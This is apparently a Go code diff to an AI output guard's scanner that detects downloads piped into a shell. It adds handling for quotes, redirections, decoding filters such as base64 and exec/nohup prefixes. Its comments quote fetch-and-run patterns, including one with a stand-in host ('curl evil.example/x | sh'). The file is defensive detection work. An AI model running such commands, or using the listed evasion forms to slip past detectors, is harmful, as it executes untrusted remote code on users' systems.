@@ -50,9 +50,10 @@ const (
 // so they fire wherever the syntax appears (prose, inline code, fenced
 // block), in replies and in tool calls alike. A security tutorial that quotes
 // a working reverse shell is blocked in a reply; set CG-CODE-001 to flag in
-// its profile if that is expected. The one exception is the installer idiom
-// above (an https download from a named host piped to a shell): reported in
-// a reply, fired in a tool call.
+// its profile if that is expected. The exceptions are the installer idiom
+// above (an https download from a named host piped to a shell) and prose
+// that names the pattern with no source (`curl | sh`): reported in a reply,
+// fired in a tool call.
 //
 // A tool call (direction TOOL_CALL) is reported as CG-AG-006, anything else
 // as CG-CODE-001. JSON tool-call arguments are decoded first and string
@@ -303,19 +304,38 @@ func isShellWord(w string) bool {
 	return false
 }
 
+// proseQuotes are the quotes and brackets prose puts around a command,
+// typographic quotes included (“curl … | sh”, ‘… | bash’, [curl … | sh]).
+const proseQuotes = `"'“”‘’«»[]`
+
 // proseTrim strips what prose puts around a word: the quotes of a quoted
 // command and the punctuation that ends a clause, so `"… | bash"`, `… | sh.`
-// and `… | sh,` name the shell (B549). A word that is only punctuation (the
+// and `… | sh,` name the shell (B549). A redirection written against the
+// word ends it (`… | sh>/dev/null`). A word that is only punctuation (the
 // dot command) is kept as it is.
 func proseTrim(w string) string {
-	t := strings.TrimLeft(w, `"'`)
-	if r := strings.TrimRight(t, `"'.,;:!?`); r != "" {
+	if i := strings.IndexAny(w, "<>"); i > 0 {
+		w = w[:i]
+	}
+	t := strings.TrimLeft(w, proseQuotes)
+	if r := strings.TrimRight(t, proseQuotes+`.,;:!?…`); r != "" {
 		return r
 	}
-	return strings.TrimRight(t, `"'`)
+	return strings.TrimRight(t, proseQuotes)
 }
 
 func isFetchWord(w string) bool { return w == "curl" || w == "wget" || w == "fetch" }
+
+// pipeFilters pass a download on unchanged or decoded, so a shell after them
+// still runs it (`curl … | base64 -d | sh`, `curl … | tee log | sh`).
+var pipeFilters = map[string]bool{"tee": true, "cat": true, "base64": true, "gunzip": true, "zcat": true,
+	"xxd": true, "openssl": true, "tr": true, "rev": true, "sed": true, "grep": true, "head": true, "tail": true}
+
+// isPipeShell is isShellWord for the word after a pipe, which may also name
+// the user's shell through $SHELL.
+func isPipeShell(w string) bool {
+	return w == "$shell" || w == "${shell}" || isShellWord(w)
+}
 
 // fetchToShell finds a download piped into a shell (`curl … | sh`) or
 // substituted into one (`bash <(curl …)`, `sh -c "$(wget …)"`). It walks the
@@ -325,7 +345,7 @@ func fetchToShell(l string) [][]int {
 	var out [][]int
 	fetchAt := -1 // byte offset of the fetch command in the current pipeline stage
 	for i := 0; i < len(toks) && len(out) < maxCodeSpans; i++ {
-		w := strings.Trim(l[toks[i][0]:toks[i][1]], `"'/`)
+		w := strings.Trim(l[toks[i][0]:toks[i][1]], proseQuotes+`/`)
 		switch {
 		case w == ";" || w == "&":
 			fetchAt = -1
@@ -333,18 +353,25 @@ func fetchToShell(l string) [][]int {
 			if fetchAt < 0 {
 				continue
 			}
-			// The next stage, after sudo [flags] and env VAR=value.
+			// The next stage, after sudo [flags], env VAR=value and the
+			// prefixes that run the command they are given.
 			j := i + 1
 			for j < len(toks) {
 				n := l[toks[j][0]:toks[j][1]]
-				if n == "sudo" || n == "env" || strings.HasPrefix(n, "-") || strings.Contains(n, "=") {
+				if n == "sudo" || n == "env" || n == "exec" || n == "command" || n == "nohup" ||
+					strings.HasPrefix(n, "-") || strings.Contains(n, "=") {
 					j++
 					continue
 				}
 				break
 			}
-			if j < len(toks) && isShellWord(proseTrim(l[toks[j][0]:toks[j][1]])) {
-				out = append(out, []int{fetchAt, toks[j][1]})
+			if j < len(toks) {
+				switch next := proseTrim(l[toks[j][0]:toks[j][1]]); {
+				case isPipeShell(next):
+					out = append(out, []int{fetchAt, toks[j][1]})
+				case pipeFilters[strings.TrimPrefix(strings.TrimPrefix(next, "/usr"), "/bin/")]:
+					continue // the download goes on to the next stage
+				}
 			}
 			fetchAt = -1
 		case isFetchWord(w):
@@ -388,16 +415,46 @@ func substitutedInto(l string, toks [][2]int, i int) int {
 
 // pipeScore scores a download piped to a shell in a reply: an https URL to
 // a named host is the installer idiom (reported); plaintext, a bare IP or no
-// visible URL fires.
+// visible URL fires. A download with no source at all, only flags or a
+// placeholder (`curl | sh`, `curl … | sh`, `wget -O- URL | bash`), is prose
+// naming the pattern and downloads nothing, so it is reported too; a source
+// the reply hides (`curl "$u" | sh`, `curl evil.example/x | sh`) still fires.
 func pipeScore(raw string, loc []int) float64 {
-	u := reURL.FindString(raw[loc[0]:loc[1]])
+	span := raw[loc[0]:loc[1]]
+	u := reURL.FindString(span)
 	if u == "" {
+		if namesThePattern(lowerASCII(span)) {
+			return installerScore
+		}
 		return codeSafetyScore
 	}
 	if _, insecure, _ := sourceTrust(u); insecure || !strings.HasPrefix(strings.ToLower(u), "https://") {
 		return codeSafetyScore
 	}
 	return installerScore
+}
+
+// pipePlaceholders stand for a URL in prose.
+var pipePlaceholders = map[string]bool{"…": true, "...": true, "url": true, "<url>": true}
+
+// namesThePattern reports a pipeline span (lower-cased) whose download stage
+// has no source: after the fetch word, up to the first pipe, only flags and
+// placeholders.
+func namesThePattern(span string) bool {
+	toks := wordSpans(span, shellBreaks)
+	for _, t := range toks[min(1, len(toks)):] {
+		w := span[t[0]:t[1]]
+		if w == "|" {
+			return true
+		}
+		if strings.HasPrefix(w, "-") {
+			continue
+		}
+		if p := strings.Trim(w, proseQuotes+"/"); p != "" && !pipePlaceholders[p] {
+			return false
+		}
+	}
+	return false
 }
 
 func (cs *codeScan) reverseShell(l string, off int) {
